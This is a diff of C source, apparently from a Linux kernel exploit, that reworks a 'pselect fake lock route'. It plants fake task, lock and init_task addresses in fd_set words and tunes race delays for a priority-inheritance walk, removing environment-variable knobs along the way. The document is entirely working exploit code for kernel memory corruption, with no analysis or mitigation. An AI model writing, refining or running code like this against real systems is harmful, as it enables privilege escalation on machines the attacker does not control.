@@ -43,19 +43,19 @@ uint64_t slide_bootid_want;
 ssize_t slide_bootid_restore_ret = -1;
 
 static int route_delay_usec(int attempt) {
-  int default_delay = pselect_custom_write_enabled() ? 0 : -1;
-  int override = env_int_range("PSELECT_ROUTE_DELAY_USEC",
-                               default_delay, -1, 1000000);
-  if (override >= 0) {
-    return override;
+  if (pselect_custom_write == 2) {
+    return 0;
   }
-
-  static const int delays[] = {
-    50000, 30000, 70000, 10000, 100000, 150000, 20000, 120000,
-  };
-
-  int count = (int)(sizeof(delays) / sizeof(delays[0]));
-  return delays[(attempt - 1) % count];
+  if (pselect_custom_write_enabled()) {
+    /* PHK110 must let select() establish its kernel stack frame before the
+     * consumer performs the PI walk.  A fixed zero delay races that setup. */
+    static const int delays[] = {
+      50000, 30000, 70000, 10000, 100000, 150000, 20000, 120000,
+    };
+    int count = (int)(sizeof(delays) / sizeof(delays[0]));
+    return delays[(attempt - 1) % count];
+  }
+  return -1;
 }
 
 void fdset_put_word(fd_set *set, int word, uint64_t value) {
@@ -100,8 +100,7 @@ static int pselect_put_global_word(
 static void pselect_put_waiter_word(
     fd_set *in, fd_set *out, fd_set *ex, int words_per_set,
     int waiter_word, uint64_t value, const char *name) {
-  int shift = env_int_range("PSELECT_SHIFT", PSELECT_WAITER_WORD_SHIFT, -14, 14);
-  int global_word = shift + waiter_word;
+  int global_word = PSELECT_WAITER_WORD_SHIFT + waiter_word;
   int placed = pselect_put_global_word(
       in, out, ex, words_per_set, global_word, value);
   if (!placed) {
@@ -135,18 +134,6 @@ void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   FD_ZERO(in);
   FD_ZERO(out);
   FD_ZERO(ex);
-
-  if (env_flag("PSELECT_SIMPLE_LAYOUT", 0)) {
-    fdset_put_word(in, 0, fake_w0);
-    fdset_put_word(in, 3, 0);
-    fdset_put_word(ex, 0,
-                   pselect_custom_write_enabled() ? fake_task :
-                   text_addr(INIT_TASK));
-    fdset_put_word(ex, 1, fake_lock);
-    fdset_put_word(ex, 2, 3);
-    fdset_put_word(ex, 3, 0);
-    return;
-  }
 
   int words_per_set = pselect_words_per_set();
   struct pselect_waiter_word {
@@ -234,8 +221,7 @@ void do_pselect_fake_lock_route(void) {
             "in0=%016llx in3=%016llx out0=%016llx ex0=%016llx "
             "ex1=%016llx ex2=%016llx ex3=%016llx\n",
             route_attempt,
-            env_flag("PSELECT_SIMPLE_LAYOUT", 0),
-            env_int_range("PSELECT_SHIFT", PSELECT_WAITER_WORD_SHIFT, -14, 14),
+            0, PSELECT_WAITER_WORD_SHIFT,
             page_base, fake_lock, fake_w0, fake_task,
             (unsigned long long)fdset_get_word(&in, 0),
             (unsigned long long)fdset_get_word(&in, 3),
@@ -268,6 +254,7 @@ void do_pselect_fake_lock_route(void) {
     int saved_errno = errno;
     pr_info("pselect post-select +%.0fms ret=%d\n", fops_elapsed_ms(&route_t0), ret);
     atomic_store(&punch_consume_go, 0);
+
     calls = atomic_load(&consumer_calls);
     success = atomic_load(&consumer_success);
     pr_info("pselect returned attempt=%d ret=%d errno=%d calls=%d success=%d delay=%d\n",
